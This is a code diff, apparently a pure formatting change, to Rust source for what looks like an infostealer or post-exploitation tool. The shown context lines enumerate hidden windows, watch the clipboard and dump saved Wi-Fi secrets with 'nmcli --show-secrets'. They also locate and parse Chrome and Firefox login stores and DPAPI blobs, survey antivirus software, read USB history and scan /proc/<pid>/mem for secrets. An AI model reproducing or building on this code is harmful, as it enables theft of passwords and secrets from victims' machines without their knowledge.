@@ -110,7 +110,10 @@ pub fn window_list() -> Result<String, String> {
     );
     match front {
         Some(text) => {
-            out.push_str(&format!("window.list: the frontmost application is {}\n", text.trim()));
+            out.push_str(&format!(
+                "window.list: the frontmost application is {}\n",
+                text.trim()
+            ));
         }
         None => {
             out.push_str(
@@ -130,7 +133,10 @@ pub fn window_list() -> Result<String, String> {
                 .map(|item| item.trim())
                 .filter(|item| !item.is_empty())
                 .collect();
-            out.push_str(&format!("window.list: {} visible applications\n", names.len()));
+            out.push_str(&format!(
+                "window.list: {} visible applications\n",
+                names.len()
+            ));
             for name in names {
                 out.push_str(&format!("  {}\n", name));
             }
@@ -149,7 +155,10 @@ pub fn window_list() -> Result<String, String> {
 pub fn window_list() -> Result<String, String> {
     if let Some(text) = run("wmctrl -lp 2>/dev/null", 20) {
         if !text.trim().is_empty() {
-            let rows: Vec<&str> = text.lines().filter(|line| !line.trim().is_empty()).collect();
+            let rows: Vec<&str> = text
+                .lines()
+                .filter(|line| !line.trim().is_empty())
+                .collect();
             let mut out = String::new();
             out.push_str(&format!("window.list: {} windows (wmctrl)\n", rows.len()));
             for row in rows {
@@ -219,7 +228,10 @@ mod win32 {
 /// session carries: the visible ones and the hidden ones, because the
 /// hidden ones are the interesting ones.
 #[cfg(windows)]
-extern "system" fn collect_window(hwnd: win32::HWND, param: *mut std::os::raw::c_void) -> win32::BOOL {
+extern "system" fn collect_window(
+    hwnd: win32::HWND,
+    param: *mut std::os::raw::c_void,
+) -> win32::BOOL {
     let rows = unsafe { &mut *(param as *mut Vec<String>) };
     let mut text = [0u16; 512];
     let length = unsafe { win32::GetWindowTextW(hwnd, text.as_mut_ptr(), 512) };
@@ -292,7 +304,11 @@ pub fn clipboard_watch(action: &str, interval_ms: u64) -> Result<String, String>
             let mut out = String::new();
             out.push_str(&format!(
                 "clipboard.watch: the watcher is {}\n",
-                if watcher_running() { "running" } else { "stopped" }
+                if watcher_running() {
+                    "running"
+                } else {
+                    "stopped"
+                }
             ));
             out.push_str(&format!(
                 "clipboard.watch: the queue holds {} items\n",
@@ -602,7 +618,10 @@ pub fn wifi_profiles() -> Result<String, String> {
                 .map(|line| line.trim())
                 .filter(|line| !line.is_empty() && !line.starts_with("Preferred"))
                 .collect();
-            out.push_str(&format!("wifi.profiles: {} preferred networks\n", rows.len()));
+            out.push_str(&format!(
+                "wifi.profiles: {} preferred networks\n",
+                rows.len()
+            ));
             for row in rows {
                 out.push_str(&format!("  {}\n", row));
             }
@@ -618,14 +637,20 @@ pub fn wifi_profiles() -> Result<String, String> {
 pub fn wifi_profiles() -> Result<String, String> {
     let mut out = String::new();
     out.push_str("wifi.profiles: the networks around the machine (nmcli)\n");
-    match run("nmcli -t -f SSID,BSSID,SIGNAL,SECURITY device wifi list 2>/dev/null", 30) {
+    match run(
+        "nmcli -t -f SSID,BSSID,SIGNAL,SECURITY device wifi list 2>/dev/null",
+        30,
+    ) {
         Some(text) => {
             let rows: Vec<&str> = text
                 .lines()
                 .map(|line| line.trim())
                 .filter(|line| !line.is_empty())
                 .collect();
-            out.push_str(&format!("wifi.profiles: {} networks in the air\n", rows.len()));
+            out.push_str(&format!(
+                "wifi.profiles: {} networks in the air\n",
+                rows.len()
+            ));
             for row in rows {
                 out.push_str(&format!("  {}\n", row));
             }
@@ -633,7 +658,10 @@ pub fn wifi_profiles() -> Result<String, String> {
         None => out.push_str("wifi.profiles: the radio did not answer (nmcli)\n"),
     }
     out.push_str("wifi.profiles: the saved networks\n");
-    match run("nmcli --show-secrets -t -f NAME,TYPE,DEVICE connection show 2>/dev/null", 30) {
+    match run(
+        "nmcli --show-secrets -t -f NAME,TYPE,DEVICE connection show 2>/dev/null",
+        30,
+    ) {
         Some(text) => {
             let rows: Vec<&str> = text
                 .lines()
@@ -644,7 +672,9 @@ pub fn wifi_profiles() -> Result<String, String> {
                 out.push_str(&format!("  {}\n", row));
             }
         }
-        None => out.push_str("  the saved networks are not readable without the rights of the user\n"),
+        None => {
+            out.push_str("  the saved networks are not readable without the rights of the user\n")
+        }
     }
     Ok(out)
 }
@@ -735,7 +765,9 @@ pub fn browser_creds() -> Result<(String, Vec<Credential>), String> {
 fn browser_files() -> Vec<(String, PathBuf)> {
     let mut out: Vec<(String, PathBuf)> = Vec::new();
     let local = if cfg!(target_os = "windows") {
-        std::env::var("LOCALAPPDATA").map(PathBuf::from).unwrap_or_default()
+        std::env::var("LOCALAPPDATA")
+            .map(PathBuf::from)
+            .unwrap_or_default()
     } else if cfg!(target_os = "macos") {
         home().join("Library/Application Support")
     } else {
@@ -759,7 +791,9 @@ fn browser_files() -> Vec<(String, PathBuf)> {
 fn firefox_logins() -> Vec<(String, PathBuf)> {
     let mut out: Vec<(String, PathBuf)> = Vec::new();
     let base = if cfg!(target_os = "windows") {
-        std::env::var("APPDATA").map(PathBuf::from).unwrap_or_default()
+        std::env::var("APPDATA")
+            .map(PathBuf::from)
+            .unwrap_or_default()
     } else if cfg!(target_os = "macos") {
         home().join("Library/Application Support")
     } else {
@@ -822,15 +856,11 @@ fn chrome_login_data(path: &PathBuf, browser: &str) -> Result<Vec<Credential>, S
 /// the passwords are an encrypted blob of NSS, which needs the key
 /// database of the profile.
 fn firefox_entries(path: &PathBuf, browser: &str) -> Result<Vec<Credential>, String> {
-    let raw = std::fs::read_to_string(path).map_err(|e| format!("the file could not be read: {e}"))?;
+    let raw =
+        std::fs::read_to_string(path).map_err(|e| format!("the file could not be read: {e}"))?;
     let mut out: Vec<Credential> = Vec::new();
     for chunk in raw.split("\"hostname\"") {
-        let host = chunk
-            .split('"')
-            .nth(3)
-            .unwrap_or("")
-            .trim()
-            .to_string();
+        let host = chunk.split('"').nth(3).unwrap_or("").trim().to_string();
         if host.is_empty() {
             continue;
         }
@@ -866,7 +896,12 @@ fn dpapi_blobs(data: &[u8]) -> Vec<Vec<u8>> {
     let mut index = 0;
     while index + 13 <= data.len() {
         if &data[index..index + 5] == marker {
-            let version = u32::from_le_bytes([data[index + 5], data[index + 6], data[index + 7], data[index + 8]]);
+            let version = u32::from_le_bytes([
+                data[index + 5],
+                data[index + 6],
+                data[index + 7],
+                data[index + 8],
+            ]);
             let length = u32::from_le_bytes([
                 data[index + 9],
                 data[index + 10],
@@ -1016,14 +1051,20 @@ pub fn av_survey() -> Result<String, String> {
 pub fn usb_history() -> Result<String, String> {
     let mut out = String::new();
     out.push_str("usb.history: the keys that were plugged in (USBSTOR)\n");
-    match run("reg query \"HKLM\\SYSTEM\\CurrentControlSet\\Enum\\USBSTOR\" /s 2>nul", 40) {
+    match run(
+        "reg query \"HKLM\\SYSTEM\\CurrentControlSet\\Enum\\USBSTOR\" /s 2>nul",
+        40,
+    ) {
         Some(text) => {
             let rows: Vec<&str> = text
                 .lines()
                 .map(|line| line.trim())
                 .filter(|line| !line.is_empty() && !line.starts_with("HKEY"))
                 .collect();
-            out.push_str(&format!("usb.history: {} values in the history\n", rows.len()));
+            out.push_str(&format!(
+                "usb.history: {} values in the history\n",
+                rows.len()
+            ));
             for row in rows.iter().take(200) {
                 out.push_str(&format!("  {}\n", row));
             }
@@ -1063,9 +1104,16 @@ pub fn usb_history() -> Result<String, String> {
 pub fn usb_history() -> Result<String, String> {
     let mut out = String::new();
     out.push_str("usb.history: the devices of the bus\n");
-    match run("lsusb 2>/dev/null || ls /sys/bus/usb/devices 2>/dev/null", 20) {
+    match run(
+        "lsusb 2>/dev/null || ls /sys/bus/usb/devices 2>/dev/null",
+        20,
+    ) {
         Some(text) => {
-            for line in text.lines().map(|line| line.trim()).filter(|line| !line.is_empty()) {
+            for line in text
+                .lines()
+                .map(|line| line.trim())
+                .filter(|line| !line.is_empty())
+            {
                 out.push_str(&format!("  {}\n", line));
             }
         }
@@ -1173,11 +1221,15 @@ pub fn proc_memory(pid: u32) -> Result<String, String> {
     let regions = match std::fs::read_to_string(&maps) {
         Ok(text) => text,
         Err(e) => {
-            return Err(format!("the memory of the process {pid} is not readable: {e}"))
+            return Err(format!(
+                "the memory of the process {pid} is not readable: {e}"
+            ))
         }
     };
     let count = regions.lines().count();
-    out.push_str(&format!("proc.memory: {count} regions of the process {pid}\n"));
+    out.push_str(&format!(
+        "proc.memory: {count} regions of the process {pid}\n"
+    ));
     let mut secrets: Vec<String> = Vec::new();
     if let Ok(memory) = std::fs::File::open(format!("/proc/{}/mem", pid)) {
         use std::io::{Read, Seek, SeekFrom};
